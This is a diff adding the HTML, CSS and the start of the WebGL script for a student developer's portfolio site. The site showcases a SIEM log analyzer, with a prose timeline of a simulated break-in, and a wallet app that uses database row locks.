@@ -1,0 +1,901 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Chaitanya Shimpi, backend developer</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="description" content="I build backends, and the tools that watch them. Final-year computer science (cyber security) student in Pune.">
+<link rel="canonical" href="https://chaitanyashimpi05.github.io/">
+<meta name="theme-color" content="#c1c3c1">
+<link rel="icon" href="icon.svg" type="image/svg+xml">
+<link rel="icon" href="icon-32.png" sizes="32x32">
+<link rel="apple-touch-icon" href="icon-180.png">
+<!-- the card people see when the link is shared -->
+<meta property="og:type" content="website">
+<meta property="og:url" content="https://chaitanyashimpi05.github.io/">
+<meta property="og:title" content="Chaitanya Shimpi">
+<meta property="og:description" content="I build backends, and the tools that watch them. Final-year computer science (cyber security) student in Pune.">
+<meta property="og:image" content="https://chaitanyashimpi05.github.io/img/preview.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="Chaitanya leaning on his name, built as tall white letters in sunlight">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="stylesheet" href="fonts.css">
+<style>
+/* Everything is black, white and plaster grey. The only colour is the thread
+   from his wrist (red and yellow), until the last section, which is its tag. */
+:root{--wall:#c1c3c1;--plaster:#f6f6f3;--ink:#000;--red:#d42a41;--yellow:#ffe08c;--soft:#a9aba9;--g:clamp(18px,4.4vw,64px);color-scheme:light}
+*{box-sizing:border-box;min-width:0}
+html{background:#000;-webkit-text-size-adjust:100%}
+body{margin:0;background:var(--wall);color:var(--ink);font:400 17px/1.55 Anek,"Segoe UI",sans-serif;overflow-x:clip}
+h1,h2,h3,p,ol,ul,figure{margin:0;padding:0}ol,ul{list-style:none}img,svg,canvas{display:block}img{max-width:100%}
+h2,.big{font-weight:800;font-stretch:75%;font-size:clamp(46px,8.4vw,124px);line-height:.9;letter-spacing:-.012em;text-wrap:balance}
+h3{font-weight:800;font-stretch:80%;font-size:clamp(27px,3vw,42px);line-height:1.02;letter-spacing:-.005em}
+a{color:inherit;text-underline-offset:.18em;text-decoration-thickness:1.5px}
+a:focus-visible,button:focus-visible{outline:3px solid var(--red);outline-offset:4px}
+.sr{position:absolute;width:1px;height:1px;overflow:hidden;clip-path:inset(50%);white-space:nowrap}
+a.sr:focus{width:auto;height:auto;clip-path:none;position:fixed;z-index:9;left:12px;top:12px;padding:12px 18px;background:#fff;color:#000;font-weight:700}
+.btn{display:inline-flex;align-items:center;min-height:48px;padding:3px 22px 0;border:0;border-radius:0;background:#000;color:#fff;font:700 17px/1.1 Anek,sans-serif;text-decoration:none;cursor:pointer}
+.btn:hover{background:var(--red)}
+.night .btn{background:#fff;color:#000}.night .btn:hover{background:var(--yellow)}
+.tag{display:block;text-decoration:none;color:#000;filter:drop-shadow(6px 8px 0 rgba(0,0,0,.28))}
+.tag span{display:block;position:relative;padding:27px 20px 12px;background:var(--yellow);font:800 17px/1.1 Anek,sans-serif;white-space:nowrap;clip-path:polygon(17px 0,calc(100% - 17px) 0,100% 17px,100% 100%,0 100%,0 17px)}
+.tag span::before{content:"";position:absolute;left:50%;top:8px;width:10px;height:10px;margin-left:-5px;border-radius:50%;background:#000}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+<script>document.documentElement.classList.add('js')</script>
+<noscript><style>h1.sr{position:static!important;width:auto!important;height:auto!important;clip-path:none!important;margin:20px;font-size:80px;line-height:.9}</style></noscript>
+</head>
+<body>
+<a class="sr" href="#work">Skip to my work</a>
+<main>
+
+<!-- ======================= the gate: name, then through the A ======================= -->
+<style>
+.gate{position:relative;background:var(--wall)}
+.js .gate{height:calc(100svh + 300svh)}
+.stage{position:relative;height:100svh;min-height:330px;overflow:hidden}
+.js .stage{position:sticky;top:0}
+#gl{position:absolute;inset:0;width:100%;height:100%;opacity:0;transition:opacity .5s}
+#gl.on{opacity:1}
+.front{position:relative;z-index:2;padding:16px clamp(16px,2vw,28px) 0}
+.front header{display:flex;justify-content:space-between;align-items:center;gap:16px}
+.front header a{display:inline-block;padding:9px 0;font-weight:700;text-decoration:none}
+.front header a:hover{text-decoration:underline}
+.front nav{display:flex;gap:clamp(16px,2.4vw,34px)}
+.front nav a{font-weight:500}
+.hello{display:grid;grid-template-columns:minmax(0,1fr) auto;gap:4px 40px;margin-top:10px}
+.hello p{font-size:clamp(19px,2.05vw,26px);line-height:1.24;font-weight:500;max-width:30em;text-wrap:pretty}
+.hello .open{font-size:17px;line-height:1.4;font-weight:400;max-width:15em}
+.hello .open a{font-weight:700}
+#pull{position:absolute;left:0;top:0;z-index:3;touch-action:none;cursor:grab;opacity:0;transform-origin:50% 13px;will-change:transform;-webkit-user-select:none;user-select:none}
+#pull:hover span{background:#fff}
+#sign{position:absolute;inset:0;width:100%;height:100%;z-index:2;pointer-events:none}
+#sign .ltr{pointer-events:auto}
+#means{position:absolute;left:0;top:0;z-index:3;opacity:0;transform-origin:50% 13px;pointer-events:none;transition:opacity .25s}
+#means.on{opacity:1}
+@media (max-width:719px){.hello{grid-template-columns:minmax(0,1fr)}.hello .open{max-width:none;font-size:16px}.hello .open i{display:none}}
+.hello .open i{font-style:normal}
+@media (min-width:1000px){.hello p:first-child span{display:block}.hello p{max-width:none}}
+/* no WebGL: the same idea, flat */
+.flat #gl,.flat #pull{display:none}
+.flat .stage{background:var(--wall)}
+.flat .stage::after{content:"";position:absolute;inset:18% 0 0;background:url(img/chaitanya-leaning.webp) 78% 100%/auto 100% no-repeat}
+.flat h1.sr{position:static;width:auto;height:auto;clip-path:none;white-space:normal;font:800 clamp(72px,19vw,300px)/.82 Anek,sans-serif;font-stretch:75%;color:var(--plaster);margin:24px clamp(16px,2vw,28px)}
+.flat .stage.in{background:url(img/gate.webp) 50% 52%/cover}.flat .stage.in::after,.flat .stage.in h1{display:none}
+</style>
+<section id="top" class="gate">
+  <div class="stage" id="stage">
+    <canvas id="gl" role="img" aria-label="The name Chaitanya as tall white letters in sunlight. Chaitanya leans on the letter I, and a red and yellow thread runs from his wrist to an arch in the middle A, where he also stands in a suit."></canvas>
+    <div class="front" id="front">
+      <header>
+        <a href="#top">Chaitanya Shimpi</a>
+        <nav aria-label="Main"><a href="#work">Work</a><a href="#sofar">So far</a><a href="#contact">Contact</a></nav>
+      </header>
+      <div class="hello" id="hello">
+        <p><span>I'm a final-year computer science (cyber security) student in Pune.</span> <span>I build backends, and the tools that watch them.</span></p>
+        <p class="open">Looking for a backend internship or a first job. <i><a href="#contact">Get in touch</a></i></p>
+      </div>
+    </div>
+    <h1 class="sr">Chaitanya Shimpi</h1>
+    <a id="pull" class="tag" href="#awake" draggable="false"><span>Pull the thread</span></a>
+    <svg id="sign" role="img" aria-label="चैतन्य, his name in Devanagari, hanging from the thread"></svg>
+    <div id="means" class="tag"><span>Sanskrit for awareness</span></div>
+  </div>
+</section>
+
+<!-- ======================= the watchtower ======================= -->
+<style>
+.awake{position:relative;aspect-ratio:4/3;background:#000;color:#fff;overflow:hidden;--lx:40.3%;--ly:17.8%}
+.awake img{position:absolute;inset:0;width:100%;height:100%;object-fit:cover}
+.awake::after{content:"";position:absolute;inset:62% 0 0;background:linear-gradient(transparent,#000 96%)}
+.beam{position:absolute;left:var(--lx);top:var(--ly);width:92%;height:46%;margin-top:-23%;margin-top:0;translate:0 -50%;transform:scaleX(1);transform-origin:0 50%;opacity:.8;background:conic-gradient(from 73deg at 0 50%,transparent,rgba(255,255,255,.55) 13deg,rgba(255,255,255,.6) 17deg,rgba(255,255,255,.55) 21deg,transparent 34deg);-webkit-mask:radial-gradient(farthest-side at 0 50%,#000,rgba(0,0,0,.35) 45%,transparent);mask:radial-gradient(farthest-side at 0 50%,#000,rgba(0,0,0,.35) 45%,transparent)}
+.lamp{position:absolute;left:var(--lx);top:var(--ly);width:26%;aspect-ratio:1;margin:-13% 0 0 -13%;background:radial-gradient(closest-side,rgba(255,255,255,.95),rgba(255,255,255,.28) 16%,transparent 70%);opacity:.6}
+.awake .big{position:absolute;z-index:1;left:51%;top:8.5%;width:46%;font-size:clamp(20px,5.1vw,98px);line-height:.95}
+.awake .big span{display:block;margin-top:.42em}
+.th{position:absolute;inset:0;width:100%;height:100%;overflow:visible;pointer-events:none;z-index:1}
+@media (max-aspect-ratio:1/1){.awake{aspect-ratio:3/4;--lx:27.3%;--ly:19.4%}.awake .big{left:41%;top:6.5%;width:55%;font-size:clamp(23px,6.9vw,70px)}.beam{height:34%}}
+</style>
+<section id="awake" class="awake">
+  <picture><source media="(min-aspect-ratio:1/1)" srcset="img/watchtower-wide.webp"><img src="img/watchtower-tall.webp" alt="Chaitanya by an old fort wall, under a tall watchtower with a radar on top" loading="lazy" decoding="async"></picture>
+  <div class="beam" id="beam"></div><div class="lamp" id="lamp"></div>
+  <p class="big">In security, awareness is most of the job. <span>So I built something that stays awake.</span></p>
+  <svg class="th" data-thread="awake" aria-hidden="true"></svg>
+</section>
+
+<!-- ======================= SIEM: 186 lines, 40 alerts, 7 incidents ======================= -->
+<style>
+.night{background:#000;color:#fff}
+.js .siem{height:calc(100svh + 270svh)}
+.room{position:relative;height:100svh;min-height:330px;overflow:hidden}
+.js .room{position:sticky;top:0}
+.wall{position:absolute;inset:22px var(--g) 22px calc(27% + var(--g));display:grid;column-gap:38px;font-family:Martian,ui-monospace,monospace;font-stretch:75%;font-weight:400;color:#6a6c6a}
+.wall .l,.wall .f{display:block;position:relative;white-space:pre;height:var(--lh);line-height:var(--lh);font-size:calc(var(--lh)*.76)}
+.wall .t{overflow:hidden;display:block}
+.wall .f{color:#fff;font-weight:700}
+.wall .l{transition:color .45s}
+.wall i{position:absolute;right:calc(100% + 5px);top:0;height:100%;display:flex;gap:2px;align-items:center;opacity:0;transform:scale(0);transition:opacity .3s,transform .3s}
+.wall i b{width:calc(var(--lh)*.46);height:calc(var(--lh)*.46);border-radius:50%;background:var(--yellow)}
+.room[data-beat="1"] .l:not(.hit),.room[data-beat="2"] .l:not(.hit){color:#373937}
+.room[data-beat="1"] .hit,.room[data-beat="2"] .hit{color:#fff}
+.room[data-beat="1"] i,.room[data-beat="2"] i{opacity:1;transform:none}
+.room svg{position:absolute;z-index:3;inset:0;width:100%;height:100%;pointer-events:none}
+.lab{position:absolute;z-index:4;left:0;top:0;padding:4px 8px 2px;background:var(--yellow);color:#000;font:700 14px/1.1 Anek,sans-serif;white-space:nowrap;opacity:0;transition:opacity .35s}
+.lab.on{opacity:1}
+.cap{position:absolute;z-index:2;left:var(--g);top:0;bottom:0;width:27%;display:flex;flex-direction:column;justify-content:center;padding-right:44px;background:#000}
+.cap h2{font-size:clamp(25px,2.3vw,34px);line-height:1;letter-spacing:0;text-wrap:initial}
+.cap .what{margin-top:8px;color:var(--soft);line-height:1.4}
+.cap .n{margin-top:clamp(20px,5vh,54px);font-weight:800;font-stretch:75%;font-size:clamp(96px,14vw,214px);line-height:.78;letter-spacing:-.02em;font-variant-numeric:tabular-nums}
+.beats{position:relative;margin-top:16px;min-height:168px}
+.beats li{position:absolute;inset:0 0 auto;opacity:0;transition:opacity .3s}
+.beats b{display:block;font-weight:800;font-stretch:80%;font-size:clamp(25px,2.3vw,34px);line-height:1.1}
+.beats p{margin-top:6px;line-height:1.42}
+.room[data-beat="0"] .beats li:nth-child(1),.room[data-beat="1"] .beats li:nth-child(2),.room[data-beat="2"] .beats li:nth-child(3){opacity:1}
+html:not(.js) .beats li{position:static;opacity:1;margin-bottom:14px}
+@media (max-width:999px) and (max-aspect-ratio:13/10){
+.cap{left:0;right:0;width:auto;bottom:auto;padding:18px var(--g) 12px;display:grid;grid-template-columns:auto minmax(0,1fr);column-gap:20px;align-items:end}
+.cap h2,.cap .what{grid-column:1/-1}.cap .n{margin-top:12px;font-size:clamp(82px,17vw,136px);line-height:.8;min-width:1.42em}.beats{margin-top:12px;min-height:118px;margin-right:22px}
+.wall{inset:auto var(--g) 16px calc(var(--g) + 12px);top:var(--capH,240px);column-gap:34px}}
+@media (max-width:599px){.cap h2{font-size:23px}.cap .what,.beats p{font-size:15.5px;line-height:1.35}.cap .n{font-size:76px}.beats{min-height:112px}.beats b{font-size:23px}.wall{column-gap:24px}.lab{display:none}}
+@media (max-height:560px) and (min-aspect-ratio:13/10){.cap{padding-right:22px}.cap h2{font-size:21px}.cap .what,.beats p{font-size:14.5px;line-height:1.3}.cap .n{font-size:74px;margin-top:14px}.beats{min-height:112px;margin-top:8px}.beats b{font-size:21px}.wall{column-gap:26px;inset-block:12px}.lab{display:none}}
+</style>
+<section id="work" class="siem night">
+  <div class="room" id="room" data-beat="0">
+    <div class="wall" id="wall" aria-hidden="true"></div>
+        <div class="cap" id="cap">
+      <h2>SIEM Analyzer</h2>
+      <p class="what">Reads a server's logs and finds the attacks in them.</p>
+      <div class="n" id="num" aria-hidden="true">186</div>
+      <ol class="beats">
+        <li><b><span class="sr">186 </span>log lines</b><p>Three files from one server. Somewhere in here, someone breaks in.</p></li>
+        <li><b><span class="sr">40 </span>alerts</b><p>39 rules go through them: 16 of my own and 23 from the open-source Sigma project. Each dot is one alert.</p></li>
+        <li><b><span class="sr">7 </span>incidents</b><p>Alerts that share an attacker or an account get tied together. Forty things to check become seven.</p></li>
+      </ol>
+    </div>
+    <svg id="strings" aria-hidden="true"></svg>
+    <div id="labs" aria-hidden="true"></div>
+  </div>
+</section>
+
+<style>
+.story{position:relative;display:grid;grid-template-columns:minmax(0,1.05fr) minmax(0,1fr);gap:0 clamp(32px,6vw,96px);padding:clamp(40px,7vw,96px) var(--g) clamp(72px,9vw,140px)}
+.story .tell{padding-left:clamp(40px,4.4vw,64px)}
+.story .tell>p{margin-top:14px;font-size:19px;color:var(--soft);max-width:30em}
+.steps{margin-top:clamp(30px,4vw,54px)}
+.steps li{position:relative;padding-bottom:clamp(24px,2.7vw,38px)}
+.steps time{font:500 13px/1 Martian,monospace;font-stretch:87%;color:var(--yellow)}
+.steps p{margin-top:7px;font-size:clamp(20px,1.85vw,26px);line-height:1.24;font-weight:500;text-wrap:pretty}
+.steps small{display:block;margin-top:5px;font-size:15px;color:var(--soft)}
+.proof{align-self:start;position:sticky;top:clamp(24px,8vh,72px)}
+.proof img{width:100%;height:auto}
+.proof figcaption,.note{margin-top:10px;font-size:15px;line-height:1.45;color:var(--soft)}
+.facts{margin:26px 0 28px;display:grid;gap:11px}
+.facts li{padding-left:24px;position:relative;line-height:1.42}
+.facts li::before{content:"";position:absolute;left:0;top:.52em;width:11px;height:4px;background:var(--red)}
+.note{margin-top:20px}
+@media (max-width:899px){.story{grid-template-columns:minmax(0,1fr)}.proof{position:static;margin-top:18px}}
+</style>
+<section class="story night" id="story">
+  <div class="tell">
+    <h3>Pull one string and it tells a story</h3>
+    <p>This one starts at 03:07 at night. It's over in 72 seconds.</p>
+    <ol class="steps" id="steps">
+      <li><time>03:07:00</time><p>Someone tries six ports to see what's open.</p><small>Port scan</small></li>
+      <li><time>03:07:02</time><p>They guess the password for the account "deploy", seven times.</p><small>SSH brute force</small></li>
+      <li><time>03:07:49</time><p>They're in. The real "deploy" had logged in from another address 40 seconds before.</p><small>Off-hours login, impossible travel</small></li>
+      <li><time>03:07:54</time><p>They open a shell as root, the account that can do anything.</p><small>Privilege escalation</small></li>
+      <li><time>03:08:02</time><p>They download a script and run it.</p><small>Suspicious shell command</small></li>
+      <li><time>03:08:06</time><p>They add a second root account called "sysupdate", so they can come back.</p><small>Privilege escalation</small></li>
+      <li><time>03:08:12</time><p>The virus scanner finds what they left behind.</p><small>Known malware signature</small></li>
+    </ol>
+  </div>
+  <div class="proof">
+    <figure><img src="img/siem-incident.webp" width="1530" height="968" loading="lazy" decoding="async" alt="The SIEM's incident screen: a critical multi-stage attack with 11 alerts between 03:07:00 and 03:08:12, the tactics it used and a timeline"><figcaption>The same break-in on the app's incident screen.</figcaption></figure>
+    <ul class="facts">
+      <li>New alerts reach the dashboard live, over WebSockets.</li>
+      <li>Sign-in uses JWT, with separate analyst and admin roles.</li>
+      <li>230+ automated tests run on every push, then the Docker image is built.</li>
+      <li>Python, FastAPI, SQLAlchemy and React.</li>
+    </ul>
+    <a class="btn" href="https://github.com/chaitanyashimpi05/siem_analyzer">See the code on GitHub</a>
+    <p class="note">The logs are samples from the project's own attack simulator. No real server was involved.</p>
+  </div>
+  <svg class="th" data-thread="story" aria-hidden="true"></svg>
+</section>
+
+<!-- ======================= PaisaFlow: the loom ======================= -->
+<style>
+.paisa{position:relative;background:var(--plaster);padding:clamp(64px,9vw,140px) var(--g) clamp(64px,8vw,120px)}
+.paisa .lead{margin-top:22px;font-size:clamp(18px,1.6vw,22px);line-height:1.42;max-width:35em;text-wrap:pretty}
+.paisa h2 span{display:block}
+@media (min-width:1000px){.paisa .open2{display:grid;grid-template-columns:auto minmax(0,1fr);gap:0 clamp(32px,5vw,80px);align-items:end}.paisa h2{white-space:nowrap;font-size:clamp(46px,7.9vw,124px)}.paisa .lead{margin:0 0 .5em}}
+.loom{margin-top:clamp(34px,5vw,64px)}
+.wal{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:clamp(6px,1.4vw,20px);font-variant-numeric:tabular-nums}
+.wal li{font-size:15px;line-height:1.2;color:#3f413f}
+.wal b{display:block;font-weight:800;font-stretch:78%;font-size:clamp(15px,2.1vw,29px);line-height:1.05;color:#000;white-space:nowrap}
+.wal.top li{padding-bottom:9px;border-bottom:5px solid #000}.wal.bot li{padding-top:9px;border-top:5px solid #000}
+.loom canvas{width:100%;height:clamp(250px,36vw,440px)}
+.desk{display:grid;grid-template-columns:minmax(0,1fr) auto;align-items:center;gap:18px 32px;margin-top:26px}
+.sum{font-variant-numeric:tabular-nums}
+.sum b{display:block;font-weight:800;font-stretch:75%;font-size:clamp(40px,6.2vw,88px);line-height:.95;letter-spacing:-.01em}
+.sum p{margin-top:4px;font-size:18px}
+.loom.bad .sum b{color:var(--red)}
+.ctl{display:flex;flex-wrap:wrap;gap:12px 22px;align-items:center}
+.sw{display:inline-flex;align-items:center;gap:12px;min-height:48px;padding:0;border:0;background:none;color:#000;font:700 17px/1 Anek,sans-serif;cursor:pointer}
+.sw u{display:block;position:relative;width:58px;height:32px;background:#000;text-decoration:none;transition:background .2s}
+.sw u::after{content:"";position:absolute;left:4px;top:4px;width:24px;height:24px;background:#fff;transform:translateX(26px);transition:transform .2s}
+.sw[aria-checked=false] u{background:var(--red)}.sw[aria-checked=false] u::after{transform:none}
+.loom .note{color:#4c4e4c;margin-top:16px;max-width:52em}
+.more{display:grid;grid-template-columns:minmax(0,1.5fr) minmax(0,1fr);gap:clamp(28px,5vw,80px);align-items:end;margin-top:clamp(56px,8vw,120px)}
+.shots{position:relative;padding-right:12%}
+.shots img{height:auto;box-shadow:12px 16px 0 rgba(0,0,0,.16)}
+.shots .ph{position:absolute;right:0;bottom:-9%;width:23%;box-shadow:9px 12px 0 rgba(0,0,0,.2)}
+.more .facts{margin:18px 0 28px}
+@media (max-width:899px){.more{grid-template-columns:minmax(0,1fr);gap:64px}.desk{grid-template-columns:minmax(0,1fr)}}
+</style>
+<section class="paisa" id="paisaflow">
+  <div class="open2">
+  <h2><span>100 transfers at once.</span> <span>Not a paisa lost.</span></h2>
+  <p class="lead">PaisaFlow is a digital wallet that runs on demo money. The hard part is the part you can't see: two payments touching the same wallet at the same moment. Try it with the locks off.</p>
+  </div>
+  <div class="loom" id="loom">
+    <ul class="wal top" id="walTop" aria-label="Wallets sending"></ul>
+    <canvas id="lc" role="img" aria-label="A hundred threads strung between five wallets, one for each transfer"></canvas>
+    <ul class="wal bot" id="walBot" aria-label="Wallets after the transfers"></ul>
+    <div class="desk">
+      <p class="sr" id="say" aria-live="polite"></p><div class="sum"><b id="sumN">₹2,40,000.00</b><p id="sumT">in all five wallets, before and after.</p></div>
+      <div class="ctl">
+        <button class="sw" id="lock" type="button" role="switch" aria-checked="true"><u></u><span>Row locks <span id="lockT">on</span></span></button>
+        <button class="btn" id="run" type="button">Send 100 transfers</button>
+      </div>
+    </div>
+    <p class="note">This is a small simulation in your browser. The project's real test does it with 20 threads against a PostgreSQL database.</p>
+  </div>
+  <div class="more">
+    <figure class="shots"><img src="img/paisaflow-admin.webp" width="1280" height="900" loading="lazy" decoding="async" alt="PaisaFlow's admin page. It says the books balance: every wallet matches its ledger, and all ledger lines add up to zero"><img class="ph" src="img/paisaflow-phone.webp" width="563" height="1218" loading="lazy" decoding="async" alt="PaisaFlow's home screen on a phone, with the balance and a chart of money in and out"></figure>
+    <div>
+      <h3>What keeps the money honest</h3>
+      <ul class="facts">
+        <li>Every transfer writes two ledger lines that add up to zero. The database rejects anything else.</li>
+        <li>A payment that gets retried still goes through only once.</li>
+        <li>A wallet can't go below zero. PostgreSQL enforces that, not just my code.</li>
+        <li>199 backend tests and 50 frontend tests.</li>
+        <li>Python, FastAPI, PostgreSQL, React and Docker.</li>
+      </ul>
+      <a class="btn" href="https://github.com/chaitanyashimpi05/paisaflow">See the code on GitHub</a>
+    </div>
+  </div>
+</section>
+
+<!-- ======================= so far ======================= -->
+<style>
+.sofar{position:relative;background:var(--wall);padding:clamp(64px,9vw,140px) var(--g) 0;overflow:clip}
+.sofar .two{display:grid;grid-template-columns:minmax(0,1.5fr) minmax(0,1fr);gap:0 clamp(24px,5vw,80px);margin-top:clamp(30px,4vw,60px)}
+.life{padding-left:clamp(40px,4.4vw,64px);padding-bottom:clamp(150px,15vw,230px)}
+.life>li{position:relative;padding-bottom:clamp(38px,4vw,60px)}
+.life .role{font-size:clamp(18px,1.5vw,21px);font-weight:600;line-height:1.35;margin-top:6px}
+.life .when{color:#333533}
+.life ul{margin-top:12px;display:grid;gap:8px;max-width:38em}
+.life dl{margin:14px 0 0;display:grid;grid-template-columns:auto minmax(0,1fr);gap:7px 22px}
+.life dt{font-weight:700}.life dd{margin:0}
+.face{clip-path:inset(-60px -60px 0);display:flex;flex-direction:column;justify-content:flex-end}
+.face img{position:sticky;bottom:0;width:min(100%,430px);height:auto;margin:0 auto;filter:drop-shadow(16px 20px 0 rgba(0,0,0,.26))}
+@media (max-width:899px){.sofar .two{grid-template-columns:minmax(0,1fr)}.face{order:-1;margin:0}.face img{position:static;width:min(72%,330px);margin:0 0 0 auto;filter:drop-shadow(12px 15px 0 rgba(0,0,0,.26))}.life{padding-top:44px;border-top:5px solid #000;margin:0 calc(var(--g)*-1);padding-inline:calc(var(--g) + 40px) var(--g)}.sofar h2{position:absolute;z-index:1}}
+@media (max-width:480px){.life dl{grid-template-columns:minmax(0,1fr);gap:0}.life dd{margin-bottom:9px}}
+</style>
+<section class="sofar" id="sofar">
+  <h2>So far</h2>
+  <div class="two">
+    <ol class="life" id="life">
+      <li><h3>Ailexity</h3><p class="role">Junior Software Developer Intern, remote</p><p class="when">July to December 2026</p>
+        <ul><li>Built the job that renews subscriptions on Ailexity Market. It charges each member's wallet every billing period, or ends unpaid plans and removes access.</li><li>Moved access control into server-side code and put the renewal endpoint behind a secret key.</li><li>Fixed file uploads that were being cut off at 10 MB.</li><li>TypeScript, Prisma and PostgreSQL.</li></ul></li>
+      <li><h3>MIT Art, Design and Technology University</h3><p class="role">B.Tech in Computer Science Engineering (Cyber Security), Pune</p><p class="when">2023 to 2027, CGPA 7.87</p></li>
+      <li><h3>Certificates</h3>
+        <ul><li>Cybersecurity Analyst, IBM</li><li>Cybersecurity Virtual Internship, Palo Alto Networks</li><li>Cloud Foundations, AWS Academy</li><li>Python for Data Science and AI, IBM on Coursera</li><li>Computational Thinking, University of Pennsylvania</li></ul></li>
+      <li><h3>Tools I've worked with</h3>
+        <dl><dt>Languages</dt><dd>Python, SQL, JavaScript, TypeScript, C, C++</dd><dt>Backend</dt><dd>FastAPI, Flask, SQLAlchemy, WebSockets</dd><dt>Databases</dt><dd>PostgreSQL, SQLite, MySQL</dd><dt>Security</dt><dd>JWT, role-based access, Argon2, bcrypt, CSRF protection, rate limiting</dd><dt>Testing</dt><dd>Pytest, Postman, Docker, GitHub Actions, Git, Linux</dd><dt>Frontend</dt><dd>React, HTML, CSS</dd></dl></li>
+    </ol>
+    <div class="face"><img src="img/chaitanya-portrait.webp" width="400" height="560" loading="lazy" decoding="async" alt="Chaitanya in glasses and a white embroidered shirt, looking at the camera"></div>
+  </div>
+  <svg class="th" data-thread="sofar" aria-hidden="true"></svg>
+</section>
+
+<!-- ======================= contact: the other end of the thread ======================= -->
+<style>
+.contact{position:relative;background:var(--wall)}
+.card{position:relative;background:var(--yellow);clip-path:polygon(clamp(34px,6vw,92px) 0,calc(100% - clamp(34px,6vw,92px)) 0,100% clamp(34px,6vw,92px),100% 100%,0 100%,0 clamp(34px,6vw,92px));display:grid;grid-template-columns:minmax(0,1.12fr) minmax(0,1fr);min-height:min(100svh,900px);padding:clamp(110px,12vw,170px) var(--g) 0;overflow:hidden}
+.hole{position:absolute;left:50%;top:clamp(26px,3.4vw,46px);width:clamp(34px,3.6vw,52px);aspect-ratio:1;border-radius:50%;background:#000;transform:translateX(-50%)}
+.card .big{font-size:clamp(82px,15.5vw,240px);line-height:.8}
+.card .ask{margin-top:clamp(20px,2.6vw,36px);font-size:clamp(19px,1.8vw,25px);line-height:1.35;max-width:24em;font-weight:500}
+.mail{display:inline-block;margin-top:clamp(26px,3vw,42px);font-weight:800;font-stretch:80%;font-size:clamp(23px,3.1vw,44px);line-height:1.1;overflow-wrap:anywhere}
+.reach{display:flex;flex-wrap:wrap;gap:12px;margin-top:22px}
+.btn.line{background:none;color:#000;box-shadow:inset 0 0 0 2px #000}.btn.line:hover{background:#000;color:#fff}
+.shoot{align-self:end;position:relative;margin-right:calc(var(--g)*-1)}
+.shoot img{width:100%;max-width:640px;height:auto;margin-left:auto}
+.flash{position:absolute;left:63%;top:29%;width:150%;aspect-ratio:1;transform:translate(-50%,-50%);border-radius:50%;background:radial-gradient(closest-side,#fff,rgba(255,255,255,.75) 18%,transparent 72%);opacity:0;pointer-events:none}
+.card footer{padding:clamp(40px,5vw,72px) 0 26px;font-size:15px}
+@media (max-width:899px){.card{grid-template-columns:minmax(0,1fr);min-height:0}.shoot{margin:14px calc(var(--g)*-1) 0 0}.shoot img{max-width:min(92%,470px)}.card footer{padding:26px 0 0}}
+</style>
+<section class="contact" id="contact">
+  <div class="card">
+    <div class="hole" id="hole"></div>
+    <div>
+      <h2 class="big">Your turn</h2>
+      <p class="ask">That's my side of it. If you're building something and need a backend intern or a junior developer, I'd like to hear about it.</p>
+      <a class="mail" href="mailto:chaitanyashimpi1010@gmail.com">chaitanyashimpi1010@gmail.com</a>
+      <div class="reach"><button class="btn" id="copy" type="button">Copy email</button><a class="btn line" href="https://www.linkedin.com/in/chaitanya-shimpi-834986322">LinkedIn</a><a class="btn line" href="https://github.com/chaitanyashimpi05">GitHub</a></div>
+      <footer>© 2026 Chaitanya Shimpi, Pune</footer>
+    </div>
+    <div class="shoot"><img src="img/chaitanya-camera.webp" width="580" height="830" loading="lazy" decoding="async" alt="Chaitanya in a yellow kurta, pointing a camera at you"><div class="flash" id="flash"></div></div>
+  </div>
+  <svg class="th" data-thread="contact" aria-hidden="true"></svg>
+</section>
+</main>
+<script src="js/three.min.js"></script>
+<script>
+{
+/* The opening scene: the name as a sunlit colonnade.
+   World units are CSS pixels on the wall (z = 0). The camera starts Zc away. */
+function makeHero(canvas, opt) {
+  const T = THREE, FOV = 26 * Math.PI / 180, th = Math.tan(FOV / 2);
+  const lin = hex => new T.Color(hex).convertSRGBToLinear();
+  const gl = new T.WebGLRenderer({ canvas, antialias: true, powerPreference: 'high-performance' });
+  gl.outputEncoding = T.sRGBEncoding;
+  gl.shadowMap.enabled = true;
+  gl.shadowMap.type = T.PCFSoftShadowMap;
+  gl.shadowMap.autoUpdate = false;
+  gl.setClearColor(0x000000, 1);
+
+  const scene = new T.Scene(), cam = new T.PerspectiveCamera(26, 1, 2, 8000);
+  const amb = new T.HemisphereLight(0xffffff, 0xd9dad8, .36), sun = new T.DirectionalLight(0xffffff, 1);
+  sun.castShadow = true;
+  scene.add(amb, sun, sun.target);
+
+  // plaster: a faint grain so big flat faces don't look like vector art
+  const grain = (() => {
+    const c = document.createElement('canvas'); c.width = c.height = 256;
+    const x = c.getContext('2d'), d = x.createImageData(256, 256);
+    let s = 7; const rnd = () => (s = (s * 16807) % 2147483647) / 2147483647;
+    for (let i = 0; i < d.data.length; i += 4) { const v = 244 + rnd() * 11; d.data[i] = d.data[i + 1] = d.data[i + 2] = v; d.data[i + 3] = 255; }
+    x.putImageData(d, 0, 0);
+    const t = new T.CanvasTexture(c); t.wrapS = t.wrapT = T.RepeatWrapping; t.encoding = T.sRGBEncoding; t.repeat.set(1 / 256, 1 / 256); return t;
+  })();
+  const white = new T.MeshLambertMaterial({ color: lin(0xf6f6f3), map: grain });
+  const wallM = new T.MeshLambertMaterial({ color: lin(0xc3c5c3), map: grain });
+  const jamb = new T.MeshLambertMaterial({ color: lin(0xe9e9e6), side: T.DoubleSide });
+
+  // two-ply thread: diagonal red and yellow stripes
+  const ply = (() => {
+    const c = document.createElement('canvas'); c.width = 64; c.height = 64; const x = c.getContext('2d');
+    x.fillStyle = '#d42a41'; x.fillRect(0, 0, 64, 64); x.fillStyle = '#ffe08c';
+    for (let k = -1; k < 2; k++) { x.beginPath(); x.moveTo(k * 64 + 34, 0); x.lineTo(k * 64 + 58, 0); x.lineTo(k * 64 + 122, 64); x.lineTo(k * 64 + 98, 64); x.fill(); }
+    const t = new T.CanvasTexture(c); t.wrapS = t.wrapT = T.RepeatWrapping; t.encoding = T.sRGBEncoding; t.anisotropy = 4; return t;
+  })();
+  const ropeM = new T.MeshLambertMaterial({ map: ply, shadowSide: T.DoubleSide, transparent: true });
+
